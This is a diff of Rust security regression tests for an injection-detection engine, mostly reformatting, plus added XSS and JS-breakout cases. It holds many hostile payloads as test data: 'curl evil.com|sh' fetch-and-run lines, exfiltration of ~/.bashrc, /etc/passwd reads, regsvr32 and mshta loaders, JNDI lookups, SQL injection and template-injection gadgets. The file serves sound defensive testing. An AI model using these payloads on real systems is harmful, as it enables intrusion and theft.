@@ -617,7 +617,10 @@ fn batch_4a_decode_context_engine_security_regressions() {
         ("Accept-Language", "en-US;q=${jndi:ldap://evil.com/a}"),
         ("Accept-Language", "en-US;x=<script>alert(1)</script>"),
         ("Accept-Encoding", "gzip;q=1.5;x=' UNION SELECT 1--"),
-        ("Accept-Language", "en-US;q=0.9%27%20UNION%20SELECT%20password%20FROM%20users--"),
+        (
+            "Accept-Language",
+            "en-US;q=0.9%27%20UNION%20SELECT%20password%20FROM%20users--",
+        ),
     ] {
         let ctx = FieldContext::new(Surface::Header).with_name(name);
         let r = eng.inspect_field(&ctx, val.as_bytes());
@@ -660,15 +663,24 @@ fn batch_4c_xss_js_security_regressions() {
     };
 
     // HTML5 `--!>` comment close
-    assert_high(b"<!-- comment --!><script>alert(1)</script>", "html5 --!> close");
+    assert_high(
+        b"<!-- comment --!><script>alert(1)</script>",
+        "html5 --!> close",
+    );
 
     // Expanded RAWTEXT close tags
-    assert_high(b"<title>x</title><img src=x onerror=alert(1)>", "rawtext title");
+    assert_high(
+        b"<title>x</title><img src=x onerror=alert(1)>",
+        "rawtext title",
+    );
     assert_high(b"<xmp>x</xmp><svg onload=alert(1)>", "rawtext xmp");
 
     // Hybrid HTML5/IE backtick attribute quoting
     assert_high(b"<a title=`x` onmouseover=alert(1)>", "ie backtick attr");
-    assert_high(b"<img alt=`a><script>alert(1)</script>", "html5 unquoted backtick >");
+    assert_high(
+        b"<img alt=`a><script>alert(1)</script>",
+        "html5 unquoted backtick >",
+    );
 
     // Tail window after MAX_TOKENS benign tags
     let mut many_tags = "<a>".repeat(600).into_bytes();
@@ -713,13 +725,34 @@ fn batch_4c_xss_js_security_regressions() {
     // JS lexer/parser edge cases: unlimited leading zeros in \u{...}, optional chaining,
     // U+2028/NBSP whitespace, regex after keywords/blocks, BigInt/spread/++/labels, comment sandwich.
     for (payload, label) in [
-        (&b"<script>\\u{00000061}lert(1)</script>"[..], "js \\u{00000061}"),
-        (b"<script>window?.['alert']?.(1)</script>", "js optional chaining"),
-        ("';\u{2028}alert\u{00A0}(1)//".as_bytes(), "js U+2028 + NBSP"),
-        (b"<script>function f(){return /a/g; alert(1)}</script>", "js regex after return"),
-        (b"<script>if (x) /a/g; alert(1)</script>", "js regex after if()"),
-        (b"<script>{ } /a/g; alert(1)</script>", "js regex after block"),
-        (b"';1n+.5;a++;lbl:alert(...[1])//", "js bigint/dot5/inc/label/spread"),
+        (
+            &b"<script>\\u{00000061}lert(1)</script>"[..],
+            "js \\u{00000061}",
+        ),
+        (
+            b"<script>window?.['alert']?.(1)</script>",
+            "js optional chaining",
+        ),
+        (
+            "';\u{2028}alert\u{00A0}(1)//".as_bytes(),
+            "js U+2028 + NBSP",
+        ),
+        (
+            b"<script>function f(){return /a/g; alert(1)}</script>",
+            "js regex after return",
+        ),
+        (
+            b"<script>if (x) /a/g; alert(1)</script>",
+            "js regex after if()",
+        ),
+        (
+            b"<script>{ } /a/g; alert(1)</script>",
+            "js regex after block",
+        ),
+        (
+            b"';1n+.5;a++;lbl:alert(...[1])//",
+            "js bigint/dot5/inc/label/spread",
+        ),
     ] {
         assert_high(payload, label);
     }
@@ -745,7 +778,10 @@ fn batch_4c_xss_js_security_regressions() {
     // 1. Forged PNG + attr / `</a>` / `<!-->` token exhaustion + trailing padding
     let png_hdr = b"\x89PNG\r\n\x1a\n\x00\x00\x00\x0dIHDR";
     for (label, flood) in [
-        ("forged png attr flood", format!("<a {}>", "x ".repeat(16_384))),
+        (
+            "forged png attr flood",
+            format!("<a {}>", "x ".repeat(16_384)),
+        ),
         ("forged png close-tag flood", "</a>".repeat(16_384)),
         ("forged png comment flood", "<!-->".repeat(16_384)),
     ] {
@@ -776,7 +812,9 @@ fn batch_4c_xss_js_security_regressions() {
         };
         let r = eng.inspect_field(&ctx, b"1");
         assert!(
-            r.best.as_ref().is_some_and(|b| b.finding.tier == Tier::High),
+            r.best
+                .as_ref()
+                .is_some_and(|b| b.finding.tier == Tier::High),
             "QueryDsl key={key} must keep High non-NoSQL finding: {}",
             describe(&r)
         );
@@ -787,8 +825,14 @@ fn batch_4c_xss_js_security_regressions() {
         (&b"'//\nalert(1)"[..], "js // newline after quote"),
         (b"'/*x*/;alert(1)//", "js block comment + ; after quote"),
         (b"'/**/+alert(1)//", "js block comment + op after quote"),
-        ("'\u{2028}alert(1)//".as_bytes(), "js U+2028 ASI after quote"),
-        ("'\u{2029}alert(1)//".as_bytes(), "js U+2029 ASI after quote"),
+        (
+            "'\u{2028}alert(1)//".as_bytes(),
+            "js U+2028 ASI after quote",
+        ),
+        (
+            "'\u{2029}alert(1)//".as_bytes(),
+            "js U+2029 ASI after quote",
+        ),
         (b"'\x0b;alert(1)//", "js VT ws after quote"),
         ("'\u{00a0};alert(1)//".as_bytes(), "js NBSP ws after quote"),
         (b"'];alert(1)//", "js single bracket breakout"),
@@ -821,7 +865,11 @@ fn batch_4c_xss_js_security_regressions() {
         u4_b64 = next;
     }
     let r = eng.inspect(&u4_b64);
-    assert!(!silent_clean(&r), "url^4(base64(xss)) must not be silent_clean: {}", describe(&r));
+    assert!(
+        !silent_clean(&r),
+        "url^4(base64(xss)) must not be silent_clean: {}",
+        describe(&r)
+    );
 
     // 6. HTML5 first-attribute-wins on `<animate>`, `<set>`, `<meta>`
     for (payload, label) in [
@@ -883,10 +931,145 @@ fn batch_4c_xss_js_security_regressions() {
         };
         let r = eng.inspect_field(&ctx, b"../.env");
         assert!(
-            r.best.as_ref().is_some_and(|b| b.finding.tier == Tier::High),
+            r.best
+                .as_ref()
+                .is_some_and(|b| b.finding.tier == Tier::High),
             "{hdr}: ../.env must detect path traversal: {}",
             describe(&r)
         );
+    }
+
+    // Re-audit Round 2 regressions (Alerts 1-7):
+    // 1. O(N) comment-skip in `strip_js_breakout_delimiter` (`"//`×32k and `"/*`×32k)
+    for (pat, label) in [
+        (&b"\"//"[..], "line comment flood"),
+        (b"\"/*", "block comment flood"),
+    ] {
+        let mut flood = Vec::with_capacity(pat.len() * 32_000 + 1);
+        for _ in 0..32_000 {
+            flood.extend_from_slice(pat);
+        }
+        flood.push(b';');
+        let start = std::time::Instant::now();
+        let _ = eng.inspect(&flood);
+        assert!(
+            start.elapsed().as_millis() < 200,
+            "{label} took {}ms (must stay O(N))",
+            start.elapsed().as_millis()
+        );
+    }
+
+    // 2. JS breakout sandwich / escaped-quote cap / over-budget `${...}` close
+    let tpl_sandwich = format!("{}${{alert(1)}}{}", "${1}".repeat(32), "${1}".repeat(8));
+    let r = eng.inspect(tpl_sandwich.as_bytes());
+    assert!(
+        r.best
+            .as_ref()
+            .is_some_and(|b| b.finding.tier >= Tier::Medium),
+        "template probe sandwich: {}",
+        describe(&r)
+    );
+    let quote_sandwich = format!(
+        "{}\";alert(1);/* {} */\"",
+        "\";for(;0;){};\"".repeat(32),
+        "\";a".repeat(8)
+    );
+    let r = eng.inspect(quote_sandwich.as_bytes());
+    assert!(
+        r.best
+            .as_ref()
+            .is_some_and(|b| b.finding.tier >= Tier::Medium),
+        "quote probe sandwich: {}",
+        describe(&r)
+    );
+    let esc_flood = format!("{}\\\\\";alert(1)//", "\\\";a".repeat(8));
+    assert_high(esc_flood.as_bytes(), "escaped quote cap tail breakout");
+    let big_tpl_obj = format!("${{({},{}alert(1))}}", "{}", "1,".repeat(2050));
+    assert_high(big_tpl_obj.as_bytes(), "over-budget template {} fallback");
+    let big_tpl_cmt = format!("${{/*}}{}*/alert(1)}}", "'a'".repeat(6000));
+    assert_high(
+        big_tpl_cmt.as_bytes(),
+        "over-budget template /* comment fallback",
+    );
+    // Benign 60-key JSON must stay clean (no FP from `xss.over_budget`).
+    let mut benign_json = String::from("{");
+    for k in 0..60 {
+        if k > 0 {
+            benign_json.push(',');
+        }
+        benign_json.push_str(&format!("\"key{k}\":\"val{k}\",\"num{k}\":{k}"));
+    }
+    benign_json.push('}');
+    let r = eng.inspect(benign_json.as_bytes());
+    assert!(r.best.is_none(), "benign 60-key JSON FP: {}", describe(&r));
+
+    // 3. Base64 tail probe with earlier printable >=16-char segment before `/`
+    for (payload, label) in [
+        (
+            &b"/api/MDEyMzQ1Njc4OWFiYz/igJQ8c2NyaXB0PmFsZXJ0KDEpPC9zY3JpcHQ+"[..],
+            "b64 /api/ prefix + non-4-aligned slash",
+        ),
+        (
+            b"token-MDEyMzQ1Njc4OWFiYz/igJQ8c2NyaXB0PmFsZXJ0KDEpPC9zY3JpcHQ+",
+            "b64 token- prefix + non-4-aligned slash",
+        ),
+        (
+            b"SGVsbG8gd29ybGQh/YT/igJQ8c2NyaXB0PmFsZXJ0KDEpPC9zY3JpcHQ+",
+            "b64 benign segment + slash + b64-with-slash",
+        ),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 4. SVG `<animate>`/`<set>` full-URI check before `;` split
+    for (payload, label) in [
+        (
+            &b"<svg><a><animate attributeName=\"href\" to=\"data:text/html;charset=utf-8,<script>alert(1)</script>\"></a></svg>"[..],
+            "svg animate data:text/html;charset",
+        ),
+        (
+            b"<svg><a><animate attributeName=\"href\" to=\"java&#x09;script:void(0);alert(1)\"></a></svg>",
+            "svg animate javascript:void(0);alert(1)",
+        ),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 5. JS breakout `[`, `.`, `instanceof`, and `in`/`of` before `(`/`[`/`/*`
+    for (payload, label) in [
+        (&b"'[alert(1)]//"[..], "js breakout ["),
+        (b"'.match(alert(1))//", "js breakout ."),
+        (b"'in(alert(1))//", "js breakout in("),
+        (b"'in[alert(1)]//", "js breakout in["),
+        (b"'in/*x*/alert(1)//", "js breakout in/*"),
+        (b"'instanceof alert(1)//", "js breakout instanceof"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 6. Stage 2b `javascript:` URI fallback past 16 benign occurrences
+    let js_uri_flood = format!(
+        "{}b=javascript:alert(1)",
+        "a=javascript:void(0)&".repeat(16)
+    );
+    assert_high(js_uri_flood.as_bytes(), "stage 2b >16 javascript:void(0)");
+
+    // 7. RAWTEXT/RCDATA close tag smuggled inside attribute quotes
+    for (payload, label) in [
+        (
+            &b"<style><p title=\"</style><img src=x onerror=alert(1)>\">"[..],
+            "style rawtext close in attr",
+        ),
+        (
+            b"<textarea><p title=\"</textarea><img src=x onerror=alert(1)>\">",
+            "textarea rcdata close in attr",
+        ),
+        (
+            b"<title><p title=\"</title><img src=x onerror=alert(1)>\">",
+            "title rcdata close in attr",
+        ),
+    ] {
+        assert_high(payload, label);
     }
 }
 
@@ -930,9 +1113,15 @@ fn batch_4d_shell_template_security_regressions() {
 
     // 3. Backslash escapes (`\'`, `\<LF>`, `\3`)
     for (payload, label) in [
-        (&b"127.0.0.1\\'a; curl evil.com|sh"[..], "escaped quote before ;"),
+        (
+            &b"127.0.0.1\\'a; curl evil.com|sh"[..],
+            "escaped quote before ;",
+        ),
         (b"; curl evil.com -A \\'", "trailing escaped quote"),
-        (b";c\\\nurl evil.com|s\\\nh", "backslash-LF line continuation"),
+        (
+            b";c\\\nurl evil.com|s\\\nh",
+            "backslash-LF line continuation",
+        ),
         (b"; python\\3 -c 'print(1)'", "escaped digit in python\\3"),
     ] {
         assert_high(payload, label);
@@ -940,7 +1129,10 @@ fn batch_4d_shell_template_security_regressions() {
 
     // 4. Redirects with shell expansions, dynamic subshells, process substitution, var folding
     for (payload, label) in [
-        (&b"; bash -c whoami < ${x:-/dev/null}"[..], "redir param expansion"),
+        (
+            &b"; bash -c whoami < ${x:-/dev/null}"[..],
+            "redir param expansion",
+        ),
         (b"; curl evil.com < ~/.bashrc", "redir tilde path"),
         (b"a=/dev/null; bash -c id < $a", "redir var fold"),
         (b"; curl evil.com > $(true)", "redir to subshell"),
@@ -951,8 +1143,14 @@ fn batch_4d_shell_template_security_regressions() {
 
     // 5. Subshell comments, case patterns, bash `$((cmd) )`, backtick starvation, depth/cap budget
     for (payload, label) in [
-        (&b"$(# )\ncurl evil.com|sh)"[..], "subshell # comment hiding )"),
-        (b"$(case x in x) curl evil.com|sh;; esac)", "subshell case pattern )"),
+        (
+            &b"$(# )\ncurl evil.com|sh)"[..],
+            "subshell # comment hiding )",
+        ),
+        (
+            b"$(case x in x) curl evil.com|sh;; esac)",
+            "subshell case pattern )",
+        ),
         (b"$((whoami) )", "bash $((cmd) ) subshell"),
     ] {
         assert_high(payload, label);
@@ -960,19 +1158,30 @@ fn batch_4d_shell_template_security_regressions() {
     let mut bt_starve = vec![b'`'; 8];
     bt_starve.extend_from_slice(&vec![b' '; 1024]);
     bt_starve.extend_from_slice(b"\"a\"\"$(curl evil.com|sh)\"");
-    assert_high(&bt_starve, "backtick starvation cannot blind later subshell");
+    assert_high(
+        &bt_starve,
+        "backtick starvation cannot blind later subshell",
+    );
 
     let mut deep_sub = b"$(".repeat(8);
     deep_sub.extend_from_slice(b"whoami");
     deep_sub.extend_from_slice(&[b')'; 8]);
     let r = eng.inspect(&deep_sub);
-    assert!(!silent_clean(&r), "deep subshell must not be silent_clean: {}", describe(&r));
+    assert!(
+        !silent_clean(&r),
+        "deep subshell must not be silent_clean: {}",
+        describe(&r)
+    );
 
     let mut long_bt = vec![b'`'];
     long_bt.extend_from_slice(&vec![b' '; 4200]);
     long_bt.extend_from_slice(b"whoami`");
     let r = eng.inspect(&long_bt);
-    assert!(!silent_clean(&r), "4200B backtick must not be silent_clean: {}", describe(&r));
+    assert!(
+        !silent_clean(&r),
+        "4200B backtick must not be silent_clean: {}",
+        describe(&r)
+    );
 
     // 6. `{#` is not a shell comment
     assert_high(b"{#; curl evil.com|sh", "brace-hash comment desync");
@@ -1005,7 +1214,10 @@ fn batch_4d_shell_template_security_regressions() {
     for (payload, label) in [
         (&b";cat${IFS-}/etc/passwd"[..], "${IFS-} separator"),
         (b";cat${IFS+}/etc/passwd", "${IFS+} separator"),
-        (b"{bash,-c,whoami,1,2,3,4,5,6,7,8,9,0,1,2,3,4,5}", "brace list >16 items"),
+        (
+            b"{bash,-c,whoami,1,2,3,4,5,6,7,8,9,0,1,2,3,4,5}",
+            "brace list >16 items",
+        ),
         (b"{b$@ash,-c,whoami}", "brace list $@ splice"),
         (b";$\"whoami\"", "bash locale-quoted $\"...\""),
         (b";cmd/c whoami", "glued cmd/c"),
@@ -1024,9 +1236,15 @@ fn batch_4d_shell_template_security_regressions() {
     let long_ps = format!("p`o`w`e`r`s`h`e`l`l -enc {}", "A".repeat(2500));
     assert_high(long_ps.as_bytes(), "powershell backtick > 2048B");
     for (payload, label) in [
-        (&b"; regsvr32.exe /s /u /i:http://evil.com/x.sct scrobj.dll"[..], "regsvr32.exe"),
+        (
+            &b"; regsvr32.exe /s /u /i:http://evil.com/x.sct scrobj.dll"[..],
+            "regsvr32.exe",
+        ),
         (b"; mshta.exe http://evil.com/x.hta", "mshta.exe"),
-        (b"; rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\"", "rundll32.exe"),
+        (
+            b"; rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\"",
+            "rundll32.exe",
+        ),
     ] {
         assert_high(payload, label);
     }
@@ -1054,9 +1272,18 @@ fn batch_4d_shell_template_security_regressions() {
 
     // 12. Unclosed foreign template prefix must not swallow subsequent real blocks
     for (payload, label) in [
-        (&b"${'{{''.__class__.__mro__[1].__subclasses__()}}"[..], "unclosed ${ before jinja"),
-        (b"{{'#set($x = ''.getClass().forName('java.lang.Runtime'))", "unclosed {{ before velocity"),
-        (b"{{'<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}", "unclosed {{ before freemarker"),
+        (
+            &b"${'{{''.__class__.__mro__[1].__subclasses__()}}"[..],
+            "unclosed ${ before jinja",
+        ),
+        (
+            b"{{'#set($x = ''.getClass().forName('java.lang.Runtime'))",
+            "unclosed {{ before velocity",
+        ),
+        (
+            b"{{'<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+            "unclosed {{ before freemarker",
+        ),
     ] {
         assert_high(payload, label);
     }
@@ -1077,12 +1304,24 @@ fn batch_4d_shell_template_security_regressions() {
 
     // 15. Jinja `{{- ... -}}`/`{%- ... -%}`, adjacent string literals, `\U0000005f`, Smarty `{php}`/`{if}`
     for (payload, label) in [
-        (&b"{{- 7*7 -}}" [..], "jinja whitespace control {{- 7*7 -}}"),
-        (b"{{+ ''['__cla' 'ss__'].__mro__ +}}", "jinja + marker & adjacent string concat"),
-        (b"{{''['\\U0000005f\\U0000005fclass\\U0000005f\\U0000005f']}}", "python \\UHHHHHHHH escape"),
+        (&b"{{- 7*7 -}}"[..], "jinja whitespace control {{- 7*7 -}}"),
+        (
+            b"{{+ ''['__cla' 'ss__'].__mro__ +}}",
+            "jinja + marker & adjacent string concat",
+        ),
+        (
+            b"{{''['\\U0000005f\\U0000005fclass\\U0000005f\\U0000005f']}}",
+            "python \\UHHHHHHHH escape",
+        ),
         (b"{php}system('id');{/php}", "smarty {php}...{/php}"),
-        (b"{php}$f='sys'.'tem';$f('id');{/php}", "smarty {php} dot-concat"),
-        (b"{if call_user_func('sys'.'tem','id')}{/if}", "smarty {if call_user_func}"),
+        (
+            b"{php}$f='sys'.'tem';$f('id');{/php}",
+            "smarty {php} dot-concat",
+        ),
+        (
+            b"{if call_user_func('sys'.'tem','id')}{/if}",
+            "smarty {if call_user_func}",
+        ),
     ] {
         let rep = eng.inspect(payload);
         assert!(
@@ -1105,5 +1344,3 @@ fn batch_4d_shell_template_security_regressions() {
         t1.elapsed()
     );
 }
-
-
